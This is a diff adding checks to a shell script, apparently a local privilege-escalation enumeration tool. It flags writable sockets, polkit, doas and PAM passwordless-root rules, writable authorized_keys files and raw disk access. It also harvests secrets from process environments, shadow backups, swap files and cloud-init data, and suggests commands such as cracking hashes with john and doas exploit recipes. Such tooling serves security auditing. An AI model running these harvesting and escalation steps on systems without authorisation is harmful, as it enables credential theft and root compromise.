+            grep -rHsoE '(PATH|PYTHONPATH|PERL5LIB|RUBYLIB|NODE_PATH|LD_LIBRARY_PATH|LD_PRELOAD)=[^" ]+' $UNIT_DIRS 2>/dev/null \
+                | grep -v ':Condition' \
+                | sed -E 's/^([^:]*):([A-Z0-9_]+)=/systemd unit \1\t\2\t/'
+            # EnvironmentFile targets of units
+            # shellcheck disable=SC2086
+            for ef in $(grep -rhsiE '^[[:space:]]*EnvironmentFile[[:space:]]*=' $UNIT_DIRS 2>/dev/null | cut -d= -f2- | sed 's/^[[:space:]]*-*//' | sort -u); do
+                [ -r "$ef" ] && grep -HsE '^[[:space:]]*(PATH|PYTHONPATH|PERL5LIB|RUBYLIB|NODE_PATH|LD_LIBRARY_PATH|LD_PRELOAD)=' "$ef" 2>/dev/null \
+                    | sed -E 's/^([^:]*):[[:space:]]*([A-Z0-9_]+)=/systemd EnvironmentFile \1\t\2\t/'
+            done
+            awk '/^ENV_(SU)?PATH/ {v=$2; sub(/^PATH=/, "", v); print "/etc/login.defs (" $1 ")\tPATH\t" v}' /etc/login.defs 2>/dev/null
+            sp=$( { printf '%s\n' "$SUDO_OUTPUT"; grep -hs secure_path /etc/sudoers /etc/sudoers.d/* 2>/dev/null; } \
+                | grep -oE 'secure_path="?[^", ]+' | head -1 | sed -E 's/secure_path="?//')
+            [ -n "$sp" ] && printf 'sudo secure_path\tPATH\t%s\n' "$sp"
+        } 2>/dev/null | sort -u
+    )
+    ENVP_BAD=$(printf '%s' "$ENVP_BAD" | grep -v '^$' | sort -u)
+    [ -n "$ENVP_BAD" ] && add_finding "$ENVP_SEV" "Search path used by root contains a directory you control" \
+        "$(printf '%s\n' "$ENVP_BAD" | cap_list 12)
+Commands, modules or libraries looked up through this variable are found in your directory first when it comes
+before the real location." \
+        "grep -rnE '(PATH|PYTHONPATH|PERL5LIB|LD_LIBRARY_PATH)=' /etc/environment /etc/default /etc/crontab /etc/cron.d /etc/systemd/system 2>/dev/null"
+
+    # Module search paths of the interpreters root scripts run under.
+    MODP_BAD=""
+    if command -v python3 >/dev/null 2>&1; then
+        while IFS= read -r d; do
+            case "$d" in /*) ;; *) continue ;; esac
+            case "$d" in "$HOME"/*) continue ;; esac
+            r=$(why_writable "$d") && MODP_BAD="${MODP_BAD}python3 sys.path: $d  ($r)
+"
+        done < <(python3 -I -c 'import sys; print("\n".join(sys.path))' 2>/dev/null)
+    fi
+    if command -v perl >/dev/null 2>&1; then
+        while IFS= read -r d; do
+            case "$d" in /*) ;; *) continue ;; esac
+            r=$(why_writable "$d") && MODP_BAD="${MODP_BAD}perl @INC: $d  ($r)
+"
+        done < <(env -u PERL5LIB -u PERL5OPT perl -e 'print join("\n", @INC), "\n"' 2>/dev/null)
+    fi
+    [ -n "$MODP_BAD" ] && add_finding HIGH "Interpreter module directory you can write" \
+        "$(printf '%s' "$MODP_BAD" | grep -v '^$' | sort -u | cap_list 8)
+Every Python/Perl program started by root imports from these directories, so a module placed
+here is loaded by root-run scripts (cron jobs, sudo-allowed scripts, services)." \
+        "python3 -c 'import sys; print(sys.path)'"
+fi
+
+# ========================= UNIX SOCKETS ============================
+# A socket is an access-control boundary like a file. One you can write to
+# lets you talk to whatever listens on it, with that process's rights.
+if [ "$IS_ROOT" -eq 0 ]; then
+    SOCKS=$(timeout 25 find / /run /tmp /var/tmp /dev/shm -xdev -type s -writable ! -user "$ME" 2>/dev/null \
+        | grep -vE '^/run/(systemd|dbus|udev|user|uuidd|avahi-daemon|nscd|lvm|pcscd|chrony|irqbalance)/|^/run/(acpid\.socket|rpcbind\.sock|snapd\.socket|snapd-snap\.socket|sdp|cups/cups\.sock)$|^/dev/log$|^/tmp/\.(X11|ICE|XIM|font)-unix/|^/snap/|^/proc/|docker\.sock$' \
+        | sort -u | head -40)
+    PS_ALL=$(ps -eo user=,args= 2>/dev/null | cut -c1-240)
+    while IFS= read -r sk; do
+        [ -n "$sk" ] || continue
+        sk_own=$(stat -c '%U' "$sk" 2>/dev/null)
+        sk_ls=$(ls -ld "$sk" 2>/dev/null)
+        sk_proc=$(printf '%s\n' "$PS_ALL" | grep -F -- "$sk" | grep -v 'gtfo-check' | head -2)
+        sk_cfg=$(timeout 5 grep -rlsF -- "$sk" /etc 2>/dev/null | head -3 | tr '\n' ' ')
+        sk_detail="$sk_ls${sk_proc:+
+process: $sk_proc}${sk_cfg:+
+named in: $sk_cfg}"
+        case "$sk" in
+            *containerd*.sock*|*crio.sock|*cri-dockerd*|*podman.sock|*buildkit*.sock|*/lxd/unix.socket|*incus*/unix.socket|*libvirt-sock*|*dockershim.sock)
+                add_finding CRIT "Writable container/VM runtime socket: $sk" \
+                    "$sk_detail
+Whoever can talk to this socket can start containers or VMs as root, the same way as docker.sock." \
+                    "ls -l $sk
+id" ;;
+            *)
+                sk_kind=""
+                printf '%s\n%s\n' "$sk" "$sk_proc" | grep -qiE 'tmux|screen' && sk_kind=term
+                [ -z "$sk_kind" ] && printf '%s\n%s\n' "$sk" "$sk_proc" | grep -qiE 'mysql|maria|pgsql|postgres|redis|mongo|memcache' && sk_kind=db
+                [ -z "$sk_kind" ] && printf '%s\n%s\n' "$sk" "$sk_proc" | grep -qiE 'fpm|fastcgi|fcgi|uwsgi|gunicorn' && sk_kind=app
+                sk_root=0
+                [ "$sk_own" = root ] && sk_root=1
+                printf '%s\n' "$sk_proc" | grep -qE '^root ' && sk_root=1
+                case "$sk_kind" in
+                    term)
+                        if [ "$sk_root" -eq 1 ]; then
+                            add_finding CRIT "Root terminal session reachable through a socket you can write: $sk" \
+                                "$sk_detail
+A tmux/screen server socket: attaching gives the shell that runs inside it." \
+                                "ls -l $sk
+ps -eo user,args | grep -E '[t]mux|[s]creen'"
+                        else
+                            add_finding HIGH "Another user's tmux/screen socket is writable: $sk" "$sk_detail" "ls -l $sk"
+                        fi ;;
+                    db)
+                        sev=MED; [ "$sk_root" -eq 1 ] && printf '%s\n' "$sk_proc" | grep -qE '^root ' && sev=HIGH
+                        add_finding "$sev" "Database socket you can connect to: $sk" \
+                            "$sk_detail
+Local socket access often needs no password. A database server running as root can read
+and write files as root." \
+                            "ls -l $sk" ;;
+                    app)
+                        sev=HIGH
+                        grep -rqsE '^[[:space:]]*user[[:space:]]*=[[:space:]]*root' /etc/php/*/fpm/pool.d /etc/php-fpm.d 2>/dev/null && sev=CRIT
+                        add_finding "$sev" "Application server socket you can write: $sk" \
+                            "$sk_detail
+Requests sent straight to a FastCGI/WSGI socket run code as the pool's user, bypassing the web server." \
+                            "ls -l $sk
+grep -rnE '^(user|group|listen)' /etc/php/*/fpm/pool.d 2>/dev/null" ;;
+                    *)
+                        if [ "$sk_root" -eq 1 ]; then
+                            add_finding HIGH "Root-owned Unix socket you can write: $sk" \
+                                "$sk_detail
+Find the program that listens here and what it accepts: a root service on a socket open to you
+is an interface to root." \
+                                "ls -l $sk
+ps -eo user,pid,args | grep -F '$(basename "$sk")'"
+                        else
+                            add_finding MED "Unix socket of user $sk_own that you can write: $sk" "$sk_detail" "ls -l $sk"
+                        fi ;;
+                esac ;;
+        esac
+    done <<< "$SOCKS"
+
+    # Abstract-namespace sockets have no file permissions at all.
+    ABS_SOCKS=$(awk '{print $NF}' /proc/net/unix 2>/dev/null | grep '^@' \
+        | grep -vE '^@/tmp/\.(X11|ICE)-unix|^@/tmp/dbus|^@/org/|^@ISCSIADM|^@userdb|^@[0-9a-f]{5,}$|^@/run/systemd|^@$' | sort -u | head -10)
+    [ -n "$ABS_SOCKS" ] && add_finding MED "Abstract-namespace Unix sockets (no permission checks)" \
+        "$(printf '%s\n' "$ABS_SOCKS" | cap_list 10)
+Any local user can connect to these. Check which process listens and what it does with input." \
+        "grep '@' /proc/net/unix"
+fi
+
+# ==================== POLKIT / DOAS / PAM / SSHD ===================
+# Ways to become root that are not sudo.
+in_my_groups() { printf ' %s ' "$MY_GROUPS" | grep -q " $1 "; }
+
+if [ "$IS_ROOT" -eq 0 ]; then
+    # --- polkit rules that say YES ---
+    while IFS= read -r pf; do
+        [ -n "$pf" ] && [ -r "$pf" ] || continue
+        case "$pf" in
+            *.rules) grep -q 'polkit\.Result\.YES' "$pf" 2>/dev/null || continue ;;
+            *)       grep -qiE '^Result(Any|Active|Inactive)[[:space:]]*=[[:space:]]*yes' "$pf" 2>/dev/null || continue ;;
+        esac
+        pk_mine=0
+        for g in $MY_GROUPS; do
+            grep -qE "isInGroup\([\"']$g[\"']\)|unix-group:$g([;[:space:]]|$)" "$pf" 2>/dev/null && pk_mine=1
+        done
+        grep -qE "subject\.user[[:space:]]*===?[[:space:]]*[\"']$ME[\"']|unix-user:($ME|\*)([;[:space:]]|$)" "$pf" 2>/dev/null && pk_mine=1
+        grep -qE 'isInGroup|subject\.user|unix-group:|unix-user:' "$pf" 2>/dev/null || pk_mine=1
+        [ "$pk_mine" -eq 0 ] && is_packaged "$pf" && continue
+        pk_lines=$(grep -nE 'action\.id|isInGroup|subject\.(user|local|active)|Result\.(YES|AUTH)|^Identity|^Action|^Result' "$pf" 2>/dev/null | head -14)
+        if [ "$pk_mine" -eq 1 ]; then
+            pk_sev=HIGH
+            grep -qE 'policykit\.exec|systemd1\.manage-unit|packagekit|org\.freedesktop\.\*|Action=\*' "$pf" 2>/dev/null && pk_sev=CRIT
+            grep -q 'action\.id' "$pf" 2>/dev/null || pk_sev=CRIT
+            add_finding "$pk_sev" "polkit rule grants you an action without a password: $pf" \
+                "$pk_lines
+You match this rule (user $ME, groups: $MY_GROUPS). org.freedesktop.policykit.exec is pkexec:
+running any program as root. systemd1.manage-units is starting and stopping services." \
+                "cat $pf
+id
+pkaction 2>/dev/null | head -40"
+        else
+            add_finding MED "polkit rule grants a passwordless action to another user or group: $pf" \
+                "$pk_lines
+Not you, but it shows which account or group is one step from root." \
+                "cat $pf"
+        fi
+    done < <(find /etc/polkit-1 /usr/share/polkit-1/rules.d /var/lib/polkit-1 /usr/local/share/polkit-1 \
+        -type f \( -name '*.rules' -o -name '*.pkla' -o -name '*.conf' \) 2>/dev/null | head -80)
+
+    # --- doas ---
+    for dc in /etc/doas.conf /usr/local/etc/doas.conf /etc/doas.d/*.conf; do
+        [ -f "$dc" ] && [ -r "$dc" ] || continue
+        DOAS_OTHER=""
+        while IFS= read -r dl; do
+            [ -n "$dl" ] || continue
+            d_ident=$(printf '%s\n' "$dl" | sed -E 's/setenv[[:space:]]*\{[^}]*\}//' | awk '{for (i=2;i<=NF;i++) if ($i !~ /^(nopass|nolog|persist|keepenv|setenv)$/) {print $i; exit}}')
+            d_as=$(printf '%s\n' "$dl" | sed -nE 's/.*[[:space:]]as[[:space:]]+([^[:space:]]+).*/\1/p')
+            d_cmd=$(printf '%s\n' "$dl" | sed -nE 's/.*[[:space:]]cmd[[:space:]]+([^[:space:]]+).*/\1/p')
+            d_mine=0
+            case "$d_ident" in
+                :*) in_my_groups "${d_ident#:}" && d_mine=1 ;;
+                "$ME") d_mine=1 ;;
+            esac
+            if [ "$d_mine" -eq 0 ] || { [ -n "$d_as" ] && [ "$d_as" != root ]; }; then
+                DOAS_OTHER="${DOAS_OTHER}${dl}
+"
+                [ "$d_mine" -eq 0 ] && continue
+            fi
+            d_np=""; case " $dl " in *" nopass "*) d_np=" [nopass]" ;; esac
+            d_env=""; case " $dl " in *" keepenv "*|*" setenv "*) d_env="
+keepenv/setenv: your environment is passed to the command (PATH, PYTHONPATH, PERL5LIB, LD_* ...)" ;; esac
+            if [ -z "$d_cmd" ]; then
+                add_finding CRIT "doas: you may run any command as ${d_as:-root}$d_np" \
+                    "$dc: $dl$d_env" "doas -u ${d_as:-root} id"
+                continue
+            fi
+            d_b=$(basename "$d_cmd")
+            d_args=""; case "$dl" in *" args"*) d_args=" (arguments are restricted: check the recipe still fits)" ;; esac
+            if d_w=$(why_writable "$d_cmd"); then
+                add_finding CRIT "doas runs $d_cmd as ${d_as:-root}, and you can change that file$d_np" \
+                    "$dc: $dl
+$d_cmd: $d_w$d_env" "ls -l $d_cmd"
+            elif d_funcs=$(is_sudo_exploitable "$d_b"); then
+                add_finding "$(sev_for_funcs "$d_funcs")" "doas $d_b as ${d_as:-root}$d_np" \
+                    "$dc: $dl
+$d_cmd  ($d_funcs)$d_args$d_env" \
+                    "doas ${d_as:+-u $d_as }$(realize "$(get_sudo_exploit "$d_b")")"
+            else
+                d_sev=MED; [ -n "$d_np" ] && d_sev=HIGH
+                add_finding "$d_sev" "doas rule for you: $d_cmd as ${d_as:-root}$d_np" \
+                    "$dc: $dl$d_env
+Not in GTFOBins. Read what the command does, which files it uses, and whether you can write them." \
+                    "ls -l $d_cmd
+file $d_cmd"
+                [ -f "$d_cmd" ] && scan_script "$d_cmd" "doas rule in $dc" 1
+            fi
+        done < <(grep -E '^[[:space:]]*permit' "$dc" 2>/dev/null)
+        [ -n "$DOAS_OTHER" ] && add_finding INFO "doas rules for other users or targets ($dc)" \
+            "$(printf '%s' "$DOAS_OTHER" | cap_list 10)" "cat $dc"
+    done
+
+    # --- PAM lines that let someone in without the normal password check ---
+    for pamf in /etc/pam.d/*; do
+        [ -f "$pamf" ] && [ -r "$pamf" ] || continue
+        svc=$(basename "$pamf")
+        while IFS= read -r pl; do
+            [ -n "$pl" ] || continue
+            case "$pl" in
+                *pam_wheel.so*trust*)
+                    pg=$(printf '%s\n' "$pl" | grep -oE 'group=[^[:space:]]+' | cut -d= -f2)
+                    [ -n "$pg" ] || pg=$(awk -F: '$1=="wheel" {print "wheel"}' /etc/group | head -1)
+                    [ -n "$pg" ] || pg=root
+                    pm=$(awk -F: -v g="$pg" '$1==g {print $4}' /etc/group 2>/dev/null)
+                    if in_my_groups "$pg"; then
+                        add_finding CRIT "PAM: members of '$pg' pass $svc without a password, and you are one" \
+                            "$pamf: $pl
+pam_wheel with 'trust' skips authentication for the group." "su -"
+                    else
+                        add_finding HIGH "PAM: members of '$pg' pass $svc without a password" \
+                            "$pamf: $pl
+members of $pg: ${pm:-(none listed)}
+Becoming any of these accounts is becoming root." "getent group $pg"
+                    fi ;;
+                *sufficient*pam_permit.so*)
+                    add_finding CRIT "PAM: $svc accepts everyone (pam_permit is sufficient)" "$pamf: $pl" "cat $pamf" ;;
+                *pam_listfile.so*)
+                    case "$pl" in *sufficient*|*'success='*) ;; *) continue ;; esac
+                    lf=$(printf '%s\n' "$pl" | grep -oE 'file=[^[:space:]]+' | cut -d= -f2)
+                    li=$(printf '%s\n' "$pl" | grep -oE 'item=[^[:space:]]+' | cut -d= -f2)
+                    lsev=MED; lnote=""
+                    if [ -n "$lf" ]; then
+                        if lw=$(why_writable "$lf"); then lsev=CRIT; lnote="
+$lf: $lw"; fi
+                        if [ -r "$lf" ]; then
+                            l_on=0
+                            if [ "$li" = group ]; then
+                                for g in $MY_GROUPS; do grep -qxF "$g" "$lf" 2>/dev/null && l_on=1; done
+                            else
+                                grep -qxF "$ME" "$lf" 2>/dev/null && l_on=1
+                            fi
+                            if [ "$l_on" -eq 1 ]; then
+                                lsev=CRIT; lnote="$lnote
+you are on the list"
+                            fi
+                            lnote="$lnote
+list contents: $(tr '\n' ' ' < "$lf" 2>/dev/null | cut -c1-120)"
+                        fi
+                    fi
+                    add_finding "$lsev" "PAM: $svc lets entries of a list file in without a password" \
+                        "$pamf: $pl$lnote" "cat $pamf
+ls -l ${lf:-/etc/pam.d}" ;;
+                *sufficient*pam_succeed_if.so*)
+                    add_finding HIGH "PAM: $svc skips authentication when a condition matches" \
+                        "$pamf: $pl
+Check whether your user or one of your groups ($MY_GROUPS) meets the condition." "cat $pamf" ;;
+            esac
+        done < <(grep -E '^[[:space:]]*auth[[:space:]]' "$pamf" 2>/dev/null)
+    done
+
+    # --- sshd: where it takes authorized keys from ---
+    SSHD_CONF=$(cat /etc/ssh/sshd_config /etc/ssh/sshd_config.d/*.conf 2>/dev/null | grep -vE '^[[:space:]]*(#|$)')
+    if [ -n "$SSHD_CONF" ]; then
+        AKF=$(printf '%s\n' "$SSHD_CONF" | awk 'tolower($1)=="authorizedkeysfile" {for (i=2;i<=NF;i++) print $i}')
+        [ -n "$AKF" ] || AKF=".ssh/authorized_keys"
+        AK_BAD=""
+        while IFS=: read -r pu _ puid _ _ phome pshell; do
+            case "$pshell" in */nologin|*/false|"") continue ;; esac
+            [ "$pu" = "$ME" ] && continue
+            for pat in $AKF; do
+                case "$pat" in none) continue ;; esac
+                ak=${pat//%u/$pu}; ak=${ak//%h/$phome}; ak=${ak//%%/%}
+                case "$ak" in /*) ;; *) ak="$phome/$ak" ;; esac
+                # only an existing home, or a key store outside the homes, is a real target
+                case "$pat" in /*) ;; *) [ -d "$phome" ] || continue ;; esac
+                akw=$(why_writable "$ak") && AK_BAD="${AK_BAD}$pu (uid $puid): $ak  ($akw)
+"
+            done
+        done < /etc/passwd
+        if [ -n "$AK_BAD" ]; then
+            ak_sev=HIGH
+            printf '%s' "$AK_BAD" | grep -q '^root ' && ak_sev=CRIT
+            add_finding "$ak_sev" "You can write the authorized_keys file sshd uses for another account" \
+                "$(printf '%s' "$AK_BAD" | cap_list 8)
+AuthorizedKeysFile: $AKF
+A public key added there logs in as that account." \
+                "grep -iE 'AuthorizedKeys|PermitRootLogin|PubkeyAuthentication' /etc/ssh/sshd_config /etc/ssh/sshd_config.d/*.conf 2>/dev/null"
+        fi
+        SSHD_ODD=$(printf '%s\n' "$SSHD_CONF" | grep -iE '^[[:space:]]*(PermitEmptyPasswords[[:space:]]+yes|AuthorizedKeysCommand|AuthorizedKeysFile[[:space:]]+/|PermitRootLogin[[:space:]]+yes|PermitUserEnvironment[[:space:]]+yes|StrictModes[[:space:]]+no)')
+        [ -n "$SSHD_ODD" ] && add_finding INFO "sshd settings worth knowing" \
+            "$(printf '%s\n' "$SSHD_ODD" | cap_list 8)" "sshd -T 2>/dev/null | head -40"
+    fi
+fi
+
+# ==================== GROUPS THAT GRANT ACCESS =====================
+# Beyond the well-known ones: any extra group is there for a reason, so
+# show what it lets you reach that others cannot.
+if [ "$IS_ROOT" -eq 0 ]; then
+    MY_PGRP=$(id -gn 2>/dev/null)
+    for grp in $MY_GROUPS; do
+        case "$grp" in
+            "$MY_PGRP"|docker|lxd|lxc|disk|shadow|adm|video|sudo|wheel|users|cdrom|floppy|audio|dip|plugdev|netdev|games|dialout|nogroup) continue ;;
+            root)
+                add_finding HIGH "Member of group 'root' (gid 0)" \
+                    "Every file that is group-root readable or writable is open to you." \
+                    "find / -xdev -group root -perm -g+w ! -perm -o+w 2>/dev/null | head -40" ;;
+            incus-admin|incus|microk8s|libvirt|libvirtd|kvm)
+                add_finding HIGH "Member of group '$grp'" \
+                    "Controls containers or virtual machines that run as root on this host." "id" ;;
+            lpadmin)
+                add_finding MED "Member of group 'lpadmin'" \
+                    "Can administer CUPS, whose scheduler runs as root (printer backends, FileDevice, error log path)." \
+                    "grep -vE '^#|^$' /etc/cups/cups-files.conf /etc/cups/cupsd.conf 2>/dev/null | head -40" ;;
+            systemd-journal)
+                add_finding MED "Member of group 'systemd-journal'" "Can read the full system journal." \
+                    "journalctl --no-pager 2>/dev/null | grep -iE 'passw|secret|token' | head -20" ;;
+        esac
+        G_OWN=$(timeout 10 find /etc /opt /srv /usr/local /var /home /mnt /media /root /run /dev -xdev -group "$grp" \
+            \( -perm -g+w -o \( -perm -g+r ! -perm -o+r \) \) ! -path '/var/lib/dpkg/*' ! -path '/var/cache/*' \
+            -exec ls -ld {} + 2>/dev/null | head -12)
+        [ -n "$G_OWN" ] || continue
+        case "$grp" in root) continue ;; esac
+        add_finding MED "Group '$grp' gives you access that other users do not have" \
+            "$(printf '%s\n' "$G_OWN" | cap_list 10)
+Written or read through group rights only. Check which of these root or a service uses." \
+            "find / -xdev -group $grp 2>/dev/null | head -40"
+    done
+fi
+
+# ================= DISKS, MOUNTS AND DEVICE NODES ==================
+if [ "$IS_ROOT" -eq 0 ]; then
+    BLK=$(find /dev -type b \( -readable -o -writable \) -exec ls -l {} + 2>/dev/null | head -12)
+    [ -n "$BLK" ] && add_finding CRIT "Block devices you can read or write directly" \
+        "$(printf '%s\n' "$BLK" | cap_list 10)
+Raw access to a disk bypasses every file permission on the filesystem it holds.
+Device behind /: $(awk '$5=="/" {print $(NF-1); exit}' /proc/self/mountinfo 2>/dev/null)" \
+        "lsblk 2>/dev/null
+df -h /"
+
+    for mdev in /dev/mem /dev/kmem /dev/port; do
+        [ -r "$mdev" ] && add_finding HIGH "$mdev is readable" "$(ls -l "$mdev" 2>/dev/null)" "ls -l $mdev"
+    done
+
+    DEVNODES=$(timeout 20 find / -xdev \( -type b -o -type c \) -not -path '/dev/*' -not -path '/proc/*' \
+        -not -path '/sys/*' -not -path '/snap/*' \( -readable -o -writable \) -exec ls -l {} + 2>/dev/null \
+        | grep -vE ' 1, +[35789] | 5, +[02] ' | head -10)
+    [ -n "$DEVNODES" ] && add_finding HIGH "Device nodes outside /dev that you can open" \
+        "$(printf '%s\n' "$DEVNODES" | cap_list 8)
+A device node works wherever it sits. A disk node in a chroot or build directory gives the same
+raw access as the one under /dev (compare the major,minor numbers with lsblk)." \
+        "lsblk 2>/dev/null
+cat /proc/partitions"
+
+    # fstab entries any user may mount, and the options they get
+    if [ -r /etc/fstab ]; then
+        FSTAB_USER=""
+        FSTAB_SEV=MED
+        while read -r fsrc fmp ftype fopts _; do
+            case "$fsrc" in '#'*|'') continue ;; esac
+            case ",$fopts," in
+                *,user,*|*,users,*|*,owner,*|*,group,*)
+                    fnote=""
+                    case ",$fopts," in *,suid,*|*,dev,*) fnote="  <- explicit suid/dev: setuid files and device nodes inside are honoured"; FSTAB_SEV=HIGH ;; esac
+                    case "$fsrc" in /*)
+                        fw=$(why_writable "$fsrc") && { fnote="$fnote  <- source: $fw"; FSTAB_SEV=CRIT; } ;;
+                    esac
+                    FSTAB_USER="${FSTAB_USER}$fsrc $fmp $ftype $fopts$fnote
+" ;;
+            esac
+            case "$fopts" in *credentials=*)
+                cf=$(printf '%s' "$fopts" | grep -oE 'credentials=[^,]+' | cut -d= -f2)
+                [ -r "$cf" ] && add_finding HIGH "Readable mount credentials file: $cf" \
+                    "fstab: $fsrc $fmp $ftype" "cat $cf" ;;
+            esac
+            case "$fopts" in *password=*|*pass=*)
+                add_finding HIGH "Password in /etc/fstab mount options" "$fsrc $fmp $ftype $fopts" "cat /etc/fstab" ;;
+            esac
+        done < /etc/fstab
+        [ -n "$FSTAB_USER" ] && add_finding "$FSTAB_SEV" "Filesystems any user may mount (fstab user/owner option)" \
+            "$(printf '%s' "$FSTAB_USER" | cap_list 6)
+'user' implies nosuid,nodev unless the entry turns them back on." \
+            "grep -vE '^#|^$' /etc/fstab"
+    fi
+
+    # logrotate runs as root in directories it is told about
+    LR_W=""
+    while IFS= read -r lp; do
+        [ -n "$lp" ] || continue
+        ld=$(dirname "$lp")
+        case "$ld" in *'*'*) ld=${ld%%/\**} ;; esac
+        [ -d "$ld" ] && [ -w "$ld" ] && LR_W="${LR_W}$lp  (directory $ld is writable by you)
+"
+    done < <(cat /etc/logrotate.conf /etc/logrotate.d/* 2>/dev/null | grep -vE '^[[:space:]]*#' \
+        | awk '/\{/ {gsub(/\{/, ""); for (i=1;i<=NF;i++) if ($i ~ /^"?\//) {gsub(/"/, "", $i); print $i}}' | sort -u)
+    [ -n "$LR_W" ] && add_finding HIGH "logrotate (root) rotates logs in a directory you can write" \
+        "$(printf '%s' "$LR_W" | cap_list 6)
+logrotate version: $(logrotate --version 2>&1 | head -1)
+Rotation creates, renames and chowns files here as root, which is racy when you own the directory." \
+        "logrotate --version 2>&1 | head -1
+grep -rn -A8 '$(printf '%s' "$LR_W" | head -1 | awk '{print $1}')' /etc/logrotate.conf /etc/logrotate.d/ 2>/dev/null"
+fi
+
+# ==================== MORE PLACES SECRETS END UP ===================
+# Password databases under other names
+for sf in /etc/shadow- /etc/gshadow /etc/gshadow- /etc/security/opasswd /etc/master.passwd \
+    /etc/shadow.bak /etc/shadow.old /etc/shadow~ /var/backups/shadow.bak /var/backups/gshadow.bak /var/backups/passwd.bak; do
+    [ "$IS_ROOT" -eq 0 ] && [ -f "$sf" ] && [ -r "$sf" ] && [ -s "$sf" ] || continue
+    grep -qE ':\$[0-9a-z]+\$' "$sf" 2>/dev/null || continue
+    add_finding HIGH "Readable copy of the password hashes: $sf" "$(ls -l "$sf" 2>/dev/null)" \
+        "cat $sf
+john --wordlist=/usr/share/wordlists/rockyou.txt $sf"
+done
+
+# Environment of processes you may inspect (same uid): services often get
+# their secrets this way, and a process that dropped privileges keeps them.
+if [ "$IS_ROOT" -eq 0 ]; then
+    MY_SID=$(ps -o sid= -p $$ 2>/dev/null | tr -d ' ')
+    ENV_HITS=""
+    ENV_N=0
+    for envf in /proc/[0-9]*/environ; do
+        [ -r "$envf" ] || continue
+        epid=${envf#/proc/}; epid=${epid%/environ}
+        [ "$(ps -o sid= -p "$epid" 2>/dev/null | tr -d ' ')" = "$MY_SID" ] && continue
+        eh=$(tr '\0' '\n' < "$envf" 2>/dev/null \
+            | grep -E '^[A-Za-z0-9_]*(PASS|PASSWD|PASSWORD|PWD|SECRET|TOKEN|API_?KEY|CREDENTIAL|PRIVATE_KEY)[A-Za-z0-9_]*=.+' \
+            | grep -vE '^(PWD|OLDPWD)=' | head -4)
+        [ -n "$eh" ] || continue
+        ENV_HITS="${ENV_HITS}pid $epid: $(tr '\0' ' ' < "/proc/$epid/cmdline" 2>/dev/null | cut -c1-90)
+$(printf '%s\n' "$eh" | cut -c1-140 | sed 's/^/    /')
+"
+        ENV_N=$((ENV_N + 1)); [ "$ENV_N" -ge 5 ] && break
+    done
+    [ -n "$ENV_HITS" ] && add_finding HIGH "Secrets in the environment of a running process" \
+        "$ENV_HITS$(reuse_hint)" \
+        "cat /proc/$(printf '%s' "$ENV_HITS" | head -1 | sed -E 's/^pid ([0-9]+).*/\1/')/environ | tr '\\0' '\\n'"
+fi
+
+# Editor leftovers next to protected files: swap files and backups keep the
+# content of a file you may not be able to read directly.
+LEFTOVERS=$(timeout 15 find /etc /opt /srv /var/www /var/backups /root /usr/local /home -maxdepth 5 -type f -readable \
+    \( -name '.*.sw[a-p]' -o -name '*~' -o -name '*.save' -o -name '*.orig' -o -name '#*#' \) -size -2000k \
+    ! -user "$ME" ! -path '*/node_modules/*' ! -path '/etc/alternatives/*' 2>/dev/null | head -30)
+if [ -n "$LEFTOVERS" ]; then
+    LEFT_INFO=""
+    while IFS= read -r lf; do
+        [ -n "$lf" ] || continue
+        lh=$(grep -aiE "$CRED_RE" "$lf" 2>/dev/null | grep -vEi "$NOISE_RE" | head -3 | tr -c '[:print:]\n' '.' | cut -c1-160)
+        if [ -n "$lh" ]; then
+            add_finding HIGH "Credentials in an editor swap/backup file: $lf" \
+                "$(printf '%s\n' "$lh" | sed 's/^/  /')
+$(reuse_hint)" "strings $lf | head -60"
+        else
+            LEFT_INFO="${LEFT_INFO}$lf
+"
+        fi
+    done <<< "$LEFTOVERS"
+    [ -n "$LEFT_INFO" ] && add_finding INFO "Readable editor swap/backup files of other users" \
+        "$(printf '%s' "$LEFT_INFO" | cap_list 8)" ""
+fi
+
+# cloud-init: collected logs and instance data carry the original user-data
+while IFS= read -r ct; do
+    [ -n "$ct" ] || continue
+    cmem=$(timeout 10 tar tzf "$ct" 2>/dev/null | grep -iE 'user-data|instance-data|cloud-config' | head -5)
+    chit=$(timeout 10 tar xzOf "$ct" 2>/dev/null | grep -aiE "$CRED_RE|^[[:space:]]*-?[[:space:]]*[a-z0-9_-]+:[^:[:space:]]+$" \
+        | grep -aiE 'passw|chpasswd|secret|token' | grep -vEi "$NOISE_RE" | head -4 | cut -c1-160)
+    [ -n "$cmem$chit" ] || continue
+    add_finding HIGH "Readable cloud-init log bundle with user-data: $ct" \
+        "$(ls -l "$ct" 2>/dev/null)
+${cmem:+contains: $(printf '%s' "$cmem" | tr '\n' ' ')}
+$(printf '%s\n' "$chit" | sed 's/^/  /')
+$(reuse_hint)" \
+        "tar tzf $ct
+tar xzOf $ct | grep -iE 'passw|secret|token'"
+done < <(timeout 15 find /var/log /var/tmp /tmp /root /home /srv /opt /var/lib/cloud /var/backups -maxdepth 4 -type f -readable \
+    \( -name 'cloud-init*.tar*' -o -name '*cloud-init*logs*' \) 2>/dev/null | head -5)
+for cj in /run/cloud-init/instance-data-sensitive.json /var/lib/cloud/instance/user-data.txt.i \
+    /var/lib/cloud/instance/vendor-data.txt /var/lib/cloud/seed/nocloud/user-data /var/lib/cloud/seed/nocloud-net/user-data; do
+    [ "$IS_ROOT" -eq 0 ] && [ -r "$cj" ] && [ -s "$cj" ] || continue
+    add_finding HIGH "Readable cloud-init instance data: $cj" \
+        "$(grep -aiE 'passw|secret|token|ssh-|chpasswd' "$cj" 2>/dev/null | head -5 | cut -c1-160 | sed 's/^/  /')" "cat $cj"
+done
+
+# Private keys kept outside ~/.ssh
+if [ "$IS_ROOT" -eq 0 ]; then
+    while IFS= read -r kf; do
+        [ -n "$kf" ] || continue
+        case "$KEYS_SEEN" in *" $kf "*) continue ;; esac
+        kown=$(stat -c '%U' "$kf" 2>/dev/null)
+        [ "$kown" = "$ME" ] && continue
+        ktype=$(head -c 200 "$kf" 2>/dev/null | grep -aoE '^-----BEGIN [A-Z ]*PRIVATE KEY' | head -1 | sed 's/^-----//')
+        [ -n "$ktype" ] || continue
+        kenc="no passphrase marker found"
+        grep -aq 'ENCRYPTED' "$kf" 2>/dev/null && kenc="passphrase-protected"
+        case "$ktype" in *OPENSSH*)
+            if sed '1d;$d' "$kf" 2>/dev/null | tr -d '\n' | base64 -d 2>/dev/null | head -c 80 | grep -aq 'none'; then
+                kenc="NOT passphrase-protected"
+            else kenc="passphrase-protected"; fi ;;
+        esac
